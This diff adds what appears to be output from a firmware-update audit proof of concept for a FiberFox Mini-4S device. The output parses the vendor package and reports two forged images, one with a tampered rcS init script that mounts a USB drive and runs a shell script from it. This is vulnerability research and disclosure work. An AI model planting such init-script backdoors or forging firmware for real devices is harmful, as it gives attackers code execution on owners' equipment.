@@ -1,0 +1,45 @@
+file      /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/FiberFox/Mini-4S__B04-16/_work/poc/x/pkg/F9_sw_D19.bin  size=16979771  sha256=b54c375c85fdd42ef94f797c26fef1edf90e9b95b82d1245ce20b416fc7b9af0
+header+0x00 version 1.053    <-> section 0: boot.bin     version 1.053    payload 15785 bytes
+header+0x08 version 1.13     <-> section 1: image.bin    version 1.13     payload 12309408 bytes
+header+0x20 version 0.231    <-> section 2: f9chip.bin   version 0.231    payload 801462 bytes
+header+0x28 version 1.031    <-> section 3: linuxcom     version 1.031    payload 547624 bytes
+header+0x10 version 1.59     <-> section 4: appmain      version 1.59     payload 3275516 bytes
+header+0x18 version 1.130    <-> section 5: Default.par  version 1.130    payload 29824 bytes
+header+0x30 machine type 'MINI4S'
+  boot.bin     payload=    15785  version=1.053    sha256=656720d7e5fad63872475c70570bd2ee6e12119b269e0cf6b43200a9adf894cb
+  image.bin    payload= 12309408  version=1.13     sha256=a0b84e4dd958490a4621ab05660f3337300b0fe41d985fa70883b9c69857f854  uImage CRC hdr=ok data=ok (1d35f4e6/b265716a)
+  f9chip.bin   payload=   801462  version=0.231    sha256=0c166b832a67922f20e4f5b51e49a72d767d83f8f80880e78122b9d61fd89b6b
+  linuxcom     payload=   547624  version=1.031    sha256=f86e7684fbb811608f6c6ccf01557bbf561b044fc8308d39cab293040012c0f5
+  appmain      payload=  3275516  version=1.59     sha256=f621466d4df8224bca7fe4faf87297a85a11c8ef178f59e12c4e1cd8b9b7153d
+  Default.par  payload=    29824  version=1.130    sha256=1252de6973edba8bdebaa3ada328e6e38a2f0d0ffef6aa062ccad187c9c11ba5
+forged /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/FiberFox/Mini-4S__B04-16/_work/poc/x/forge/F9_sw_D19.bin
+  size 16979771 (vendor 16979771), sha256 639cb59565b8b4b49104bc0ab424cefdc213ac3739ba3d17183afa771157df1b
+  bytes differing from the vendor file: 63
+  boot.bin     version 1.053 -> 9.999  payload 15785 -> 15785 bytes  changed=True  sha256=9d89f5026ac62429028e09a39426718bd18542fed474da45d0c2c31102d758f6
+  image.bin    version 1.13 -> 9.999  payload 12309408 -> 12309408 bytes  changed=True  sha256=f5bbbc9e0e70e821d3234b32bc07f79cbb78e137ae275c4ec9f11a722efc476b
+  f9chip.bin   version 0.231 -> 9.999  payload 801462 -> 801462 bytes  changed=True  sha256=82b8ffa7c87d03f58fe2dd1fc4acda54adf89a45f850bc00a276cda0c4717dcf
+  linuxcom     version 1.031 -> 9.999  payload 547624 -> 547624 bytes  changed=True  sha256=1bb0abe943bbed34e6e39b3ee5ec0d9740cfd754fb54c3b557b217ec5991cc15
+  appmain      version 1.59 -> 9.999  payload 3275516 -> 3275516 bytes  changed=True  sha256=05170dc88bde526e02260bdc3d0b601f8cd08923479cd517fd76e5ddcae1858a
+  Default.par  version 1.130 -> 9.999  payload 29824 -> 29824 bytes  changed=False sha256=1252de6973edba8bdebaa3ada328e6e38a2f0d0ffef6aa062ccad187c9c11ba5
+  uImage CRCs inside the forged image.bin: header=ok data=MISMATCH (stored values 1d35f4e6/b265716a are stale: not re-stamped)
+  tampered /etc/init.d/rcS inside the forged kernel initramfs (same length, cpio headers untouched):
+     USBDEVICE=/dev/sda1
+     MOUNTPATH=/media/
+     SHELLNAME=$MOUNTPATH/usr.sh
+     if [ -e "$USBDEVICE" ];then
+     	mount -t vfat $USBDEVICE $MOUNTPATH
+     	sh $SHELLNAME
+     fi
+  expected sha256 of the files the updater will write to /tmp (payload + 12-byte trailer):
+    556b0edd692e240734798c66ab7bd4459a3b11910ddc39ec18d78ea064c927d9  /tmp/boot.bin
+    d221d41d4f9c773446a1f421b7098205453055c2583382ad8cdb6577453ab9c0  /tmp/image.bin
+    cad0fb1af28bdd02187198321f88eb43073844646be72a727b45e8bdfe507d07  /tmp/f9chip.bin
+    56703ed60bb229de8cba3b663058d2b7a5764a4ffff4f87dd75c7a8a46549345  /tmp/linuxcom
+    892aacba1644969c49ec686020e69de8372326a63a9f622866068c28c7b25932  /tmp/appmain
+    a191f1609af5563c23d0f87a96afccdb5b0cbc7cf58541175001f53273ff145c  /tmp/Default.par
+forged /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/FiberFox/Mini-4S__B04-16/_work/poc/x/forge/F9_sw_D19.appmain.bin
+  size 16979771 (vendor 16979771), sha256 2c3387a8ccc09d9c48d7fcf555974f70b04d277c9bdbe0bf189dfa7b19456cc8
+  bytes differing from the vendor file: 6
+  variant B: header + all version strings identical to the vendor file; only the appmain payload differs
+  appmain  version 1.59 (unchanged)  payload 3275516 -> 3275516 bytes  sha256 f621466d4df8224bca7fe4faf87297a85a11c8ef178f59e12c4e1cd8b9b7153d -> 05170dc88bde526e02260bdc3d0b601f8cd08923479cd517fd76e5ddcae1858a
+  file the updater will write: f0da9155d4acb0e73c5ca7c084344ea00a16f0824a0a4d64c7b78503d50a3657  /tmp/appmain
